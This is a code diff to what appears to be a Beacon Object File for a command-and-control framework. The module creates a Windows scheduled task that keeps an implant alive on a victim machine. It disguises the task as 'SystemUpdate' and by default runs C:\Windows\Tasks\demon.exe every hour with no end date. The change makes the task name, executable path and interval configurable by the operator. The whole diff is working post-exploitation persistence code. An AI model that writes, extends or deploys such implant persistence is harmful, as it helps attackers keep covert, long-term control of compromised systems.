@@ -52,6 +52,29 @@ void go(char* args, int len) {
     ULARGE_INTEGER uli;
     wchar_t wszStartTime[64];
 
+    // Parse arguments: task_name (z-string), exe_path (z-string), interval (z-string, optional)
+    datap parser;
+    wchar_t* argTaskName = NULL;
+    wchar_t* argExePath = NULL;
+    wchar_t* argInterval = NULL;
+    int argTaskNameLen = 0;
+    int argExePathLen = 0;
+    int argIntervalLen = 0;
+
+    BeaconDataParse(&parser, args, len);
+    argTaskName = (wchar_t*)BeaconDataExtract(&parser, &argTaskNameLen);
+    argExePath  = (wchar_t*)BeaconDataExtract(&parser, &argExePathLen);
+    argInterval = (wchar_t*)BeaconDataExtract(&parser, &argIntervalLen);
+
+    // Fall back to defaults when arguments are empty or missing
+    wchar_t* taskName = (argTaskName && argTaskNameLen > 1) ? argTaskName : L"SystemUpdate";
+    wchar_t* exePath  = (argExePath  && argExePathLen  > 1) ? argExePath  : L"C:\\Windows\\Tasks\\demon.exe";
+    wchar_t* interval = (argInterval && argIntervalLen > 1) ? argInterval : L"PT1H";
+
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] Task name : %S\n", taskName);
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] Executable: %S\n", exePath);
+    BeaconPrintf(CALLBACK_OUTPUT, "[*] Interval  : %S\n", interval);
+
     OleAut32$VariantInit(&varPassword);
     OleAut32$VariantInit(&vtEmpty);
     varPassword.vt = VT_EMPTY;
@@ -166,12 +189,8 @@ void go(char* args, int len) {
         // Get the repetition pattern
         hr = pTimeTrigger->lpVtbl->get_Repetition(pTimeTrigger, &pRepetitionPattern);
         if (SUCCEEDED(hr)) {
-            // Set interval to 1 hour (PT1H in ISO 8601 duration format)
-            bstrInterval = OleAut32$SysAllocString(L"PT1H");
+            bstrInterval = OleAut32$SysAllocString(interval);
             pRepetitionPattern->lpVtbl->put_Interval(pRepetitionPattern, bstrInterval);
-
-            // Set duration to indefinite (empty string means indefinite)
-            // Or you can set a specific duration like "P1D" for 1 day
             pRepetitionPattern->lpVtbl->put_StopAtDurationEnd(pRepetitionPattern, VARIANT_FALSE);
         }
     }
@@ -191,12 +210,12 @@ void go(char* args, int len) {
 
     hr = pAction->lpVtbl->QueryInterface(pAction, &IID_IExecAction, (void**)&pExecAction);
     if (SUCCEEDED(hr)) {
-        bstrExecutable = OleAut32$SysAllocString(L"C:\\Windows\\Tasks\\demon.exe");
+        bstrExecutable = OleAut32$SysAllocString(exePath);
         pExecAction->lpVtbl->put_Path(pExecAction, bstrExecutable);
     }
 
     // Register the task
-    bstrTaskName = OleAut32$SysAllocString(L"SystemUpdate");
+    bstrTaskName = OleAut32$SysAllocString(taskName);
 
     hr = pRootFolder->lpVtbl->RegisterTaskDefinition(
         pRootFolder,
@@ -211,8 +230,9 @@ void go(char* args, int len) {
     );
 
     if (SUCCEEDED(hr)) {
-        BeaconPrintf(CALLBACK_OUTPUT, "[+] Scheduled task created successfully\n");
-        BeaconPrintf(CALLBACK_OUTPUT, "[+] First execution in 5 minutes, then every hour\n");
+        BeaconPrintf(CALLBACK_OUTPUT, "[+] Scheduled task '%S' created successfully\n", taskName);
+        BeaconPrintf(CALLBACK_OUTPUT, "[+] Executable: %S\n", exePath);
+        BeaconPrintf(CALLBACK_OUTPUT, "[+] First execution in 5 minutes, then every %S\n", interval);
     } else {
         BeaconPrintf(CALLBACK_ERROR, "[-] Failed to register task: 0x%x\n", hr);
     }
